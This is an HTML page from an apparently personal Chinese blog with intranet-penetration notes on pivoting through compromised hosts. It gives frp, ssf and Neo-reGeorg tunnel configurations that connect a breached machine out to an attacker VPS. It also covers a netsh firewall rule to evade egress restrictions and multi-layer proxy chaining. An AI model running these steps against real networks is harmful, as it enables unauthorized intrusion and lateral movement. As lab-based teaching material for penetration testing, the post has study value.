@@ -1,0 +1,759 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+  
+<head>
+  <meta charset="utf-8">
+  <meta name="author" content="董沅鑫, yuanxin.me@gmail.com" />
+  
+  
+  
+  <title>frp 代理合集 | 隐形卟</title>
+
+  <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+
+  
+    <meta name="keywords" content="内网渗透,代理转发,内网渗透,代理转发,frp,reGeorg," />
+  
+
+  <script>
+    console.log('\n%c Hexo-theme-bmw v4.0 ' + '%c 🎉 https://github.com/dongyuanxin/theme-bmw 🎉\n' + '\n%c View demo online ' + '%c 🔍 https://godbmw.com/ 🔍  \n' , 'color: #fadfa3; background: #030307; padding:3px 0;', '', 'color: #fadfa3; background: #030307; padding:3px 0;', '');
+  </script>
+
+  
+    <meta name="description" content="日常随笔">
+  
+
+  
+
+  
+    <link rel="icon" href="/images/favicon.ico">
+    <link rel="apple-touch-icon" href="/images/touch-icon.png">
+  
+
+  <link href="https://cdn.bootcss.com/fancybox/3.5.2/jquery.fancybox.min.css" rel="stylesheet">
+  
+<link rel="stylesheet" href="/css/base.css">
+<link rel="stylesheet" href="/icon/iconfont.css">
+<link rel="stylesheet" href="/css/github-markdown.css">
+<link rel="stylesheet" href="/css/highlight.css">
+
+
+  
+<script src="/js/util.js"></script>
+<script src="/js/valine.min.js"></script>
+
+
+  
+
+  
+    <link href="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.css" rel="stylesheet">
+    <script src="https://cdn.bootcss.com/aplayer/1.10.1/APlayer.min.js" async></script>
+  
+
+  
+    <link href="https://cdn.bootcss.com/social-share.js/1.0.16/css/share.min.css" rel="stylesheet">
+  
+  
+  <script src="//cdn.bootcss.com/jquery/3.3.1/jquery.min.js" async></script>
+  
+  
+
+<meta name="generator" content="Hexo 8.1.1"></head>
+
+  <body>
+
+    
+
+    <div id="app">
+
+      <div class="header-wrap">
+  <header>
+    <div class="site-brand">
+      <div class="site-title">
+        <a href="/">日常随笔，谁家正经人谁做笔记啊 ！！！</a>
+      </div>
+    </div>
+    <nav class="site-navigation">
+      <ul class="nav-menu">
+      
+        <li class="nav-item" data-path="/">
+          
+            <a 
+              href="/"
+              target="_self"
+            >
+              主页
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/archives/">
+          
+            <a 
+              href="/archives/"
+              target="_self"
+            >
+              归档
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/categories/">
+          
+            <a 
+              href="/categories/"
+              target="_self"
+            >
+              分类
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/tags/">
+          
+            <a 
+              href="/tags/"
+              target="_self"
+            >
+              标签
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/friends/">
+          
+            <a 
+              href="/friends/"
+              target="_self"
+            >
+              友链
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="/about/">
+          
+            <a 
+              href="/about/"
+              target="_self"
+            >
+              关于
+            </a>
+          
+        </li>
+      
+        <li class="nav-item" data-path="">
+          
+            <a href="javascript:void(0);" v-else>抓到我</a>
+            <ul class="nav-menu--dropdown">
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    Github
+                  </a>
+                </li>
+              
+                <li>
+                  <a 
+                    href="#" 
+                    target="_blank"
+                  >
+                    知乎
+                  </a>
+                </li>
+              
+            </ul>
+          
+        </li>
+      
+      </ul>
+    </nav>
+    <i class="iconfont icon-menu"></i>
+  </header>
+</div>
+
+<script>
+  let links = document.querySelectorAll('.nav-item');
+  for(let link of links){
+    let childrenLink = link.querySelector('ul');
+    link.addEventListener('mouseenter', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown active";
+      }
+    })
+    link.addEventListener('mouseleave', () => {
+      if(childrenLink) {
+        childrenLink.className = "nav-menu--dropdown";
+      }
+    })
+  }
+  let rootRealPath = getRealPath(window.location.pathname, true);
+  for(let link of links) {
+    let linkPath = link.getAttribute("data-path");
+    if(linkPath && getRealPath(linkPath, true) === rootRealPath) {
+      link.className = "nav-item hover";
+    }
+  }
+
+  let iconMenu = document.querySelector("i.iconfont.icon-menu"),
+    iconMenuClicked = false;
+  let navDOM = document.querySelector("nav.site-navigation");
+  iconMenu.addEventListener("click", () => {
+    iconMenuClicked 
+      ? navDOM.className = "site-navigation active"
+      : navDOM.className = "site-navigation";
+    iconMenuClicked = !iconMenuClicked;
+  })
+</script>
+
+      
+
+
+
+
+
+
+
+
+<div class="container post-index">
+
+  
+
+<div class="post">
+  <h1 class="article-title">
+    <span>frp 代理合集</span>
+  </h1>
+  <div class="article-top-meta">
+    <span>
+      发布 : 
+      2021-12-04
+    </span>
+    
+      <span>
+        分类 : 
+          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
+            内网渗透
+          </a>
+      </span>
+    
+    
+      <span>
+        浏览 : <span class="article-timer" data-identity="frp 代理合集"></span>
+      </span>
+    
+  </div>
+
+  
+
+  <div class="article-content">
+    <div class="markdown-body">
+      <h3 id="frp-ssf-Regeorg代理"><a href="#frp-ssf-Regeorg代理" class="headerlink" title="frp ,ssf,Regeorg代理"></a>frp ,ssf,Regeorg代理</h3><h4 id="frp-映射端口到公网ip上"><a href="#frp-映射端口到公网ip上" class="headerlink" title="frp 映射端口到公网ip上"></a>frp 映射端口到公网ip上</h4><h5 id="1-服务端配置-frps-ini"><a href="#1-服务端配置-frps-ini" class="headerlink" title="1.服务端配置 frps.ini"></a>1.服务端配置 frps.ini</h5><p># frps.ini<br>[common]<br>bind_port &#x3D; 7000 #服务端配置端口<br>token &#x3D; abcd123 #token校验<br>服务端运行: frps.exe -c frps.ini</p>
+<h5 id="2-客户端配置-frpc-ini"><a href="#2-客户端配置-frpc-ini" class="headerlink" title="2.客户端配置 frpc.ini"></a>2.客户端配置 frpc.ini</h5><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">#frpc.ini</span><br><span class="line">[common]</span><br><span class="line">server_addr = ip   #服务端公网ip</span><br><span class="line">server_port = 7000           #与服务端配置端口一致</span><br><span class="line">token = abcd123            #token 与服务端一致</span><br><span class="line">[socks5]                #映射名称</span><br><span class="line">type = tcp               #连接方式类型</span><br><span class="line">local_ip = 127.0.0.1           #内网主机IP 可以是127.0.0.1 也可以是具体ifconfig的IP</span><br><span class="line">local_port = 3389           #内网要映射的端口</span><br><span class="line">remote_port = 10003         #内网映射出去通过公网访问的端口</span><br><span class="line">客户端运行frpc.exe -c frpc.ini</span><br></pre></td></tr></table></figure>
+
+<h4 id="ssf-流量代理"><a href="#ssf-流量代理" class="headerlink" title="ssf 流量代理"></a>ssf 流量代理</h4><h5 id="一-目的：将公网主机代理到目标内网主机中"><a href="#一-目的：将公网主机代理到目标内网主机中" class="headerlink" title="一 目的：将公网主机代理到目标内网主机中"></a>一 目的：将公网主机代理到目标内网主机中</h5><p>1.（攻击者）公网服务器：ssfd -p 10001</p>
+<p><img src="/images/notes/090/image-20201129114133000.png" alt="image-20201129114133000"></p>
+<p>2.目标内网主机：ssf -F 10002 -p 10001 公网服务器ip，上传ssf,cers到内网</p>
+<p><img src="/images/notes/090/image-20201129114133001.png" alt="image-20201129114133001"></p>
+<ol start="3">
+<li>公网服务器 proxifier添加配置，就可以访问到目标主机内网，用处：爆破内网弱口令服务，内网渗透，系统漏洞</li>
+</ol>
+<p><img src="/images/notes/090/image-20201129114133002.png" alt="image-20201129114133002"></p>
+<p><img src="/images/notes/090/image-20201129114133003.png" alt="image-20201129114133003"></p>
+<h4 id="二-正向代理目标服务器流量到服务器-突破只进不出防火墙策略（流量只允许入禁止出的情况下）"><a href="#二-正向代理目标服务器流量到服务器-突破只进不出防火墙策略（流量只允许入禁止出的情况下）" class="headerlink" title="二.正向代理目标服务器流量到服务器-突破只进不出防火墙策略（流量只允许入禁止出的情况下）"></a>二.正向代理目标服务器流量到服务器-突破只进不出防火墙策略（流量只允许入禁止出的情况下）</h4><p>1.客户端（目标内网服务器）：上传ssfd.exe和certs<br>执行：ssfd.exe -p 5555<br>添加防火墙入站策略：netsh advfirewall firewall add rule name&#x3D;”ssf1” dir&#x3D;in action&#x3D;allow protocol&#x3D;TCP localport&#x3D;5555<br>2.服务端（攻击者公网服务器）<br>执行：ssf.exe -D 1051 -p 5555 114.111.111.114 （目标外网IP）<br>使用proxifer 软件进行代理设置，流量走1051端口<br>公网机器就能直接连接 目标外网IP+远程端口<br>参考：<a target="_blank" rel="noopener" href="http://www.ttk7.cn/post-95.html">http://www.ttk7.cn/post-95.html</a></p>
+<h5 id="Neo-Regeorg正向代理"><a href="#Neo-Regeorg正向代理" class="headerlink" title="Neo-Regeorg正向代理"></a>Neo-Regeorg正向代理</h5><p>环境：<br>攻击者：192.168.1.176<br>web1服务器:192.168.19.143<br>web2服务器:11.11.11.11<br>攻击者可以访问到web1</p>
+<p><img src="/images/notes/090/image-20201129114133004.png" alt="image-20201129114133004"></p>
+<p>web1 可以访问到web2</p>
+<p><img src="/images/notes/090/image-20201129114133005.jpg" alt="image-20201129114133005"></p>
+<p>攻击者访问不了web2 ，web2不出网</p>
+<p><img src="/images/notes/090/image-20201129114133006.png" alt="image-20201129114133006"></p>
+<ol>
+<li>设置密码生成 ：python neoreg.py generate -k password</li>
+</ol>
+<p><img src="/images/notes/090/image-20201129114133007.png" alt="image-20201129114133007"></p>
+<p>会生成文件各种脚本语言的文件到 neoreg_servers文件夹</p>
+<p><img src="/images/notes/090/image-20201129114133008.png" alt="image-20201129114133008"></p>
+<p>2.把文件上传到web1服务器</p>
+<p><img src="/images/notes/090/image-20201129114133009.jpg" alt="image-20201129114133009"></p>
+<p>3.使用 neoreg.py 连接 web1服务器，将攻击机的流量转发到web1服务器上。执行：python3 neoreg.py -k 111333 -u <a target="_blank" rel="noopener" href="http://ddcms.com/tunnel.php">http://ddcms.com/tunnel.php</a></p>
+<p><img src="/images/notes/090/image-20201129114133010.png" alt="image-20201129114133010"></p>
+<p>4.使用proxifier 添加一个代理，代理模式选择socks5，地址为127.0.0.1，端口为1080。</p>
+<p><img src="/images/notes/090/image-20201129114133011.png" alt="image-20201129114133011"></p>
+<ol start="5">
+<li>设置代理规则，添加测试mstsc</li>
+</ol>
+<p><img src="/images/notes/090/image-20201129114133012.png" alt="image-20201129114133012"></p>
+<p>设置代理前远程web1 无法连接：</p>
+<p><img src="/images/notes/090/image-20201129114133013.png" alt="image-20201129114133013"></p>
+<p>使用代理后能直接访问到web2</p>
+<p><img src="/images/notes/090/image-20201129114133014.png" alt="image-20201129114133014"></p>
+<h3 id="frp代理2"><a href="#frp代理2" class="headerlink" title="frp代理2"></a>frp代理2</h3><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line">服务端</span><br><span class="line"></span><br><span class="line">[common]</span><br><span class="line">bind_port = 7000              -------FRP本地监听端口，客户端通过该端口进行连接</span><br><span class="line">auto_token = xxx     			-------FRP客户段连接服务器端的时候会验证本token值</span><br><span class="line">dashboard_port = 7500			-------FRP有一个web管理页面，该web网站使用的端口</span><br><span class="line">dashboard_user = admin			-------FRP访问web管理页面时的账号名</span><br><span class="line">dashboard_pwd = admin			-------FRP访问web管理页面时的密码</span><br><span class="line">[http]</span><br><span class="line">type = tcp					-------FRP客户段连接服务器端使用的协议。</span><br><span class="line">local_ip = 127.0.0.1				-------FRP服务器端的IP地址</span><br><span class="line">local_port = 8080				-------在代理过程中FRP服务器段使用的端口		</span><br><span class="line">remote_port = 8080			-------在代理的过程中FRP客户端使用的端口</span><br></pre></td></tr></table></figure>
+
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">[common]</span><br><span class="line">bind_port = 7000</span><br><span class="line">auto_token = xxx</span><br><span class="line">dashboard_port = 7500</span><br><span class="line">dashboard_user = admin</span><br><span class="line">dashboard_pwd = admin</span><br><span class="line">[http]</span><br><span class="line">type = tcp</span><br><span class="line">local_ip = 127.0.0.1</span><br><span class="line">local_port = 8080	</span><br><span class="line">remote_port = 8080</span><br></pre></td></tr></table></figure>
+
+<p>客户端</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">[common]</span><br><span class="line">server_addr = 1.15.139.205</span><br><span class="line">server_port = 7000 </span><br><span class="line">auto_token = xxx  			 </span><br><span class="line"></span><br><span class="line">[http]</span><br><span class="line">type = tcp</span><br><span class="line">local_ip = 127.0.0.1</span><br><span class="line">local_port = 8080</span><br><span class="line">remote_port = 8080</span><br><span class="line"></span><br><span class="line">local_port（在客户端侦听）和remote_port（在服务器上公开）用于进/出server_portfrp系统的流量，而用于 frps 之间。</span><br></pre></td></tr></table></figure>
+
+<h6 id="frp-建立socks5流量代理"><a href="#frp-建立socks5流量代理" class="headerlink" title="frp 建立socks5流量代理"></a>frp 建立socks5流量代理</h6><p>公网vps服务端：<br>frps -cfrps.ini<br>frps.ini</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">简单配置</span><br><span class="line"></span><br><span class="line"># frps.ini</span><br><span class="line">[common]</span><br><span class="line">bind_port = 7000</span><br></pre></td></tr></table></figure>
+
+<p>frpc -cfrpc.ini<br>客户端frpc.ini</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">[common]</span><br><span class="line">server_addr = vps ip</span><br><span class="line">server_port = 7000</span><br><span class="line"></span><br><span class="line">#socks5 配置</span><br><span class="line">[socks5]</span><br><span class="line">type = tcp</span><br><span class="line">remote_port = 6000</span><br><span class="line">plugin=socks5</span><br></pre></td></tr></table></figure>
+
+<p>最后配置proxifier 工具，填写ip为vps ip，端口为6000即可以</p>
+<h3 id="内网渗透frp代理1"><a href="#内网渗透frp代理1" class="headerlink" title="内网渗透frp代理1"></a>内网渗透frp代理1</h3><p>情况一：有一台公网VPS（VPS IP：192.168.1.10），攻击机（PC A IP :192.168.11.11）,通过webshell拿到得被入侵主机PC B IP（192.168.0.1）<br>要达到的效果：A（攻击机）———–&gt; 流量代理到 B（被入侵的主机），进行内网渗透<br>利用frp达到的代理效果：A———–&gt;VPS————&gt;B</p>
+<h5 id="配置代理"><a href="#配置代理" class="headerlink" title="配置代理"></a>配置代理</h5><h5 id="一-frp文件配置"><a href="#一-frp文件配置" class="headerlink" title="一.frp文件配置"></a>一.frp文件配置</h5><p>1.VPS的frps.ini 文件配置如下<br>bind_port &#x3D; 9999 #frps本地监听端口，客户端通过该端口进行连接<br>auto_token &#x3D; xxx #设置客户端连接时的验证密码<br>#FRP有一个web管理页面，该web网站使用的端口，可以设置，也可以设置<br>dashboard_port &#x3D; 7500<br>dashboard_user &#x3D; admin #FRP访问web管理页面时的账号名<br>dashboard_pwd &#x3D; admin #FRP访问web管理页面时的密码</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"># frps.ini</span><br><span class="line">[common]</span><br><span class="line">bind_port = 9999</span><br><span class="line">auto_token = 123456</span><br><span class="line">dashboard_port = 9998</span><br><span class="line">dashboard_user = 123456</span><br><span class="line">dashboard_pwd = 123456</span><br></pre></td></tr></table></figure>
+
+<p>上传frps,frps.ini文件到vps。<br>2.被入侵主机上的frpc.ini 文件配置<br>server_addr &#x3D; vps ip #vpsip地址<br>server_port &#x3D; vps # 与vps配置的监听端口一致<br>auto_token &#x3D; 123456 #连接时的验证密码，与vps配置的一致<br>[socks5] # 命名名称<br>type &#x3D; tcp # 走tcp连接<br>local_ip &#x3D; 127.0.0.1 #可以填写具体的ip地址，也可以是本地回环地址<br>plugin &#x3D; socks5 #流量类型 socks5<br>plugin_user &#x3D; admin #socks5 设置用户名<br>plugin_passwd &#x3D; admin #socks5 设置密码<br>use_encryption &#x3D; true #选择加密<br>use_compression &#x3D; true #流量压缩？？<br>local_port &#x3D; 3389<br>remote_port &#x3D; 10000</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line">#frpc.ini</span><br><span class="line">[common]</span><br><span class="line">server_addr = 192.168.1.10</span><br><span class="line">server_port = 9999</span><br><span class="line">auto_token = 123456</span><br><span class="line">[socks5]</span><br><span class="line">type = tcp</span><br><span class="line">local_ip = 127.0.0.1</span><br><span class="line">plugin = socks5</span><br><span class="line">plugin_user = admin</span><br><span class="line">plugin_passwd = admin</span><br><span class="line">use_encryption = true</span><br><span class="line">use_compression = true</span><br><span class="line">local_port = 3389</span><br><span class="line">remote_port = 10000</span><br></pre></td></tr></table></figure>
+
+<h6 id="无配置文件版"><a href="#无配置文件版" class="headerlink" title="无配置文件版"></a>无配置文件版</h6><p>网络环境：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">环境模拟：</span><br><span class="line">本地主机：192.168.1.11</span><br><span class="line">服务端(公网ip模拟 192.168.216.131，仅主机模式1 192.168.202.129 ):</span><br><span class="line">内网主机（192.168.202.128 仅主机模式1）：</span><br><span class="line"></span><br><span class="line">本地主机可以访问到192.168.216.131网段</span><br></pre></td></tr></table></figure>
+
+<p>vps 服务器上执行监听</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">frps_windows_64.exe -p 8008  #进行连接的端口</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/090/image-20211204215820000.png" alt="image-20211204215820000"></p>
+<p>内网主机执行连接</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">frpc_windows_64.exe -p 8008 -f 8007 -t 192.168.202.129 #-p 参数与服务端端口一样，-f是进行代理的端口，-t 是服务端ip</span><br></pre></td></tr></table></figure>
+
+<p><img src="/images/notes/090/image-20211204215820001.png" alt="image-20211204215820001"></p>
+<p>本地主机192.168.1.11上配置代理：</p>
+<p><img src="/images/notes/090/image-20211204215820002.png" alt="image-20211204215820002"></p>
+<p>配置之后可以访问</p>
+<p><img src="/images/notes/090/image-20211204215820003.png" alt="image-20211204215820003"></p>
+<p>如果出现多重内网网络环境，可以循环配置<br>假如：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">环境模拟：</span><br><span class="line">本地主机：192.168.1.11 #本地主机与服务端互通，与第一层内网不通，本地主机可以访问到192.168.216.131</span><br><span class="line">服务端(公网ip模拟 192.168.216.131，仅主机模式1 192.168.202.129 ):</span><br><span class="line"></span><br><span class="line">一层内网主机（192.168.202.128 仅主机模式1,仅主机模式2 192.168.24.128）：192.168.202.1/24 #第一层内网可以与服务端互通</span><br><span class="line">二层内网主机（192.168.24.129 仅主机模式2）：192.168.24.1/24 #第二层内网可以与第一层内网互通，与服务端不通</span><br></pre></td></tr></table></figure>
+
+<p>在上面的情况下，一层内网主机中再做一个frps服务端， 在拿到的二层内网主机中做为客户端，且-f端口参数 与二层内网主机客户端-f 8007 一致<br>第一层内网主机开启服务端：<br>第二层内网主机连接第一层内网主机服务端本地添加第二层内网段</p>
+<p><img src="/images/notes/090/image-20211204215820004.png" alt="image-20211204215820004"></p>
+<p><img src="/images/notes/090/image-20211204215820005.png" alt="image-20211204215820005"></p>
+<p><img src="/images/notes/090/image-20211204215820006.png" alt="image-20211204215820006"></p>
+
+    </div>
+  </div>
+  
+    <div class="copy-right">
+      <div class="markdown-body">
+        <blockquote>
+        
+        
+          本文作者 : 隐形卟 <br/>
+        
+        原文链接 : <a href="">https://k1y2lik.github.io/2021/12/04/frp%20%E4%BB%A3%E7%90%86%E5%90%88%E9%9B%86/</a><br>
+        版权声明 : 本博客所有文章仅用于学习，禁止用来进行一切非法用途！
+        </blockquote>
+      </div>
+    </div>
+  
+  
+  
+    <div class="social-share"
+  style="margin-top: -2rem"
+  data-wechat-qrcode-title="<p>微信扫一扫</p>"
+  data-wechat-qrcode-helper="<p>微信右上角, 扫一扫分享</p>"
+   data-sites="qzone, qq, weibo, wechat, douban, google, facebook, twitter" 
+  
+>
+  <span style="color: #6b7487; font-size: 1.4rem;">分享到: </span>
+</div>
+<script src="https://cdn.bootcss.com/social-share.js/1.0.16/js/social-share.min.js" async>
+  
+
+  
+
+  <div class="article-footer">
+    <div class="article-meta pull-left">
+      <span>
+        
+          <i class="iconfont icon-06tags"></i>标签: 
+          
+          <span class="span--tag">
+            <a href="/tags/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
+              #内网渗透
+            </a>
+          </span>
+          
+          <span class="span--tag">
+            <a href="/tags/%E4%BB%A3%E7%90%86%E8%BD%AC%E5%8F%91/">
+              #代理转发
+            </a>
+          </span>
+          
+          <span class="span--tag">
+            <a href="/tags/frp/">
+              #frp
+            </a>
+          </span>
+          
+          <span class="span--tag">
+            <a href="/tags/reGeorg/">
+              #reGeorg
+            </a>
+          </span>
+          
+        
+      </span>
+    </div>
+    <div class="article-meta pull-right">
+    </div>
+  </div>
+</div>
+
+
+  <aside id="sidebar">
+    <p id="sidebar-header"></p>
+    <ol id="sidebar-toc"></ol>
+  </aside>
+  <script async>setTimeout(generateToc, 10);</script>
+
+
+  <nav class="post-navigation">
+    
+      <div class="nav-pre">
+        <i class="iconfont icon-prev"></i>
+        上一篇:
+        <a href="/2021/12/04/%E7%AB%AF%E5%8F%A3%E8%BD%AC%E5%8F%91%E5%B7%A5%E5%85%B7%E5%90%88%E9%9B%86/" target="_self">端口转发工具合集</a>
+      </div>
+    
+    
+      <div class="nav-next">
+        下一篇:
+        <a href="/2021/12/04/linux%20mysql%20udf%E6%8F%90%E6%9D%83/" target="_self">linux mysql udf提权</a>
+        <i class="iconfont icon-next"></i>
+      </div>
+    
+  </nav>
+
+  
+    <a href="#comment" class="comment-anchor"></a>
+<div class="comment-title"><i class="iconfont icon-footprint"></i> 留下足迹 <i class="iconfont icon-footprint"></i></div>
+<div id="vcomments"></div>
+
+<script defer>
+  if( true ) {
+    let path = getRealPath()
+    new Valine({
+      el: "#vcomments",
+      appId: "",
+      appKey: "",
+      notify: false,
+      verify: false,
+      avatar: "robohash",
+      placeholder: "正确填写邮箱, 才能及时收到回复哦♪(^∇^*)",
+      path
+    });
+  }
+</script>
+   
+
+  
+    <script defer>
+const valineAPI = (() => {
+  try {
+    AV.init("", "");
+  } catch(error) {}
+  const isExist = (identity) => {
+    identity = identity || getRealPath();
+    let query = new AV.Query('Timer');
+    return new Promise((resolve, reject) => {
+      query.equalTo("identity", identity);
+      query.find().then(results => {
+        resolve(results.length > 0);
+      }, error => reject(error));
+    })
+  }
+
+  const _get = (identity) => {
+    let query = null;
+    if(identity && identity instanceof Array){
+      let querys = [];
+      for(let i = 0; i < identity.length; ++i) {
+        querys[i] = new AV.Query('Timer');
+        querys[i].equalTo('identity', identity[i]);
+      }
+      query = AV.Query.or.apply(null ,querys);
+    } else {
+      identity = identity || getRealPath();
+      query = new AV.Query("Timer");
+      query.equalTo("identity", identity);
+    }
+
+    return new Promise((resolve, reject) => {
+      query.find()
+      .then(results => resolve(results))
+      .catch(error => reject(error))
+    })
+  }
+
+  const create = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let Todo = AV.Object.extend('Timer');
+      let todo = new Todo();
+      todo.set("times", 1);
+      todo.set("identity", identity);
+      todo.save().then(res => resolve(true), error => reject(error));
+    })
+  }
+
+  const update = (identity) => {
+    identity = identity || getRealPath();
+    return new Promise((resolve, reject) => {
+      let query = new AV.Query('Timer');
+      query.equalTo("identity", identity);
+      query.find().then(todos => {
+        todos.forEach(todo => {
+          todo.set("times", todo.attributes.times + 1);
+        });
+        return AV.Object.saveAll(todos);
+      }).then(todos => resolve(true), error => reject(error));
+    })
+  }
+
+  return {
+    isExist,
+    _get,
+    update,
+    create
+  }
+})()
+
+const calcAndWriteTimes = () => {
+  let isPost = true;
+
+  let timerAllDOM = document.querySelectorAll(".article-timer");
+
+  if(isPost) {
+    let identity = timerAllDOM[0].getAttribute("data-identity");
+    valineAPI.isExist(identity)
+    .then(exist => {
+      if(exist) {
+        return valineAPI.update(identity);
+      }
+      return new Promise(resolve => resolve(true));
+    })
+    .then( succuess => valineAPI._get(identity))
+    .then( result => timerAllDOM[0].innerText = result[0].attributes.times)
+    .catch(error => console.log(error.message))
+    return ;
+  }
+
+  let timerDOMCache = {};
+
+  for(let timerDOM of timerAllDOM) {
+    let identity = timerDOM.getAttribute("data-identity");
+    if(timerDOMCache.hasOwnProperty(identity)){
+      timerDOMCache[identity].dom.push(timerDOM);
+    }else{
+      timerDOMCache[identity] = {
+        dom: [timerDOM],
+        times: undefined
+      };
+    }
+  }
+
+  let identities = Object.keys(timerDOMCache);
+  valineAPI._get(identities).then(results => {
+    for(let result of results) {
+      let {identity, times} = result.attributes;
+      timerDOMCache[identity].times = times;
+      timerDOMCache[identity].dom.map(item => item.innerText = times);
+    }
+    for(let identity of identities) {
+      if(timerDOMCache[identity].times){
+        continue;
+      }
+      timerDOMCache[identity].dom.map(item => item.innerText = 1);
+      valineAPI.create(identity);
+    }
+  }).catch(error => console.log(error.message))
+}
+
+if(true){
+  calcAndWriteTimes();
+}
+</script>
+   
+
+</div>
+
+
+      <footer>
+  <p class="site-info">
+    博客已萌萌哒运行<span id="time-to-now"></span><span class="my-face">(●'◡'●)ﾉ♥</span>
+    <br>
+    
+    <br>
+    
+  </p>
+</footer>
+
+
+
+<script>
+const timeToNowDOM = document.querySelector("#time-to-now");
+const startTimestamp = new Date(2020, 7, 10).getTime();
+
+const updateTimeStr = () => {
+  let offset = parseInt(
+      (new Date().getTime() - startTimestamp) / 1000,
+      10
+    ),
+    day = Math.floor(offset / 86400),
+    hour = Math.floor((offset % 86400) / 3600),
+    minute = Math.floor(((offset % 86400) % 3600) / 60),
+    second = Math.floor(((offset % 86400) % 3600) % 60);
+  timeToNowDOM.innerHTML =
+    day + "天" + hour + "小时" + minute + "分钟" + second + "秒";
+  setTimeout(updateTimeStr, 500);
+}
+
+setTimeout(updateTimeStr, 500);
+</script>
+
+
+      <div class="back-to-top hidden">
+  <span>
+    <i class="iconfont icon-60"></i><span></span>%
+  </span>
+</div>
+
+<script>
+const updateIconToTop = percent => {
+  let dom = document.querySelector(".back-to-top span span");
+  dom.innerText = percent;
+  if(percent < 1) {
+    document.querySelector(".back-to-top").className = "back-to-top hidden";
+  } else {
+    document.querySelector(".back-to-top").className = "back-to-top";
+  }
+}
+
+const handleScoll = () => {
+  let isRunning = false;
+  return () => {
+    if (isRunning) return;
+    isRunning = true;
+    window.requestAnimationFrame(timestamp => {
+      let scrollTop =
+          document.documentElement.scrollTop || document.body.scrollTop,
+        scrollHeight =
+          document.documentElement.scrollHeight ||
+          document.body.scrollHeight,
+        clientHeight =
+          document.documentElement.clientHeight ||
+          document.body.clientHeight;
+      isRunning = false;
+      if (scrollTop <= 1) {
+        updateIconToTop(0);
+        return;
+      }
+      if (scrollTop + clientHeight >= scrollHeight) {
+        updateIconToTop(100);
+      } else {
+        updateIconToTop(parseInt(
+          100 * scrollTop / (scrollHeight - clientHeight),
+          10
+        ));
+      }
+    });
+  };
+}
+
+const backToTop = () => {
+  let scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop,
+    delay = 10,
+    time = 200;
+  if (scrollTop <= 20) {
+    document.documentElement.scrollTop = 0;
+    document.body.scrollTop = 0;
+    return;
+  }
+  let step = Math.ceil(scrollTop * delay / time);
+  let timer = setInterval(() => {
+    scrollTop =
+      document.documentElement.scrollTop || document.body.scrollTop;
+    if (scrollTop - step <= 0) {
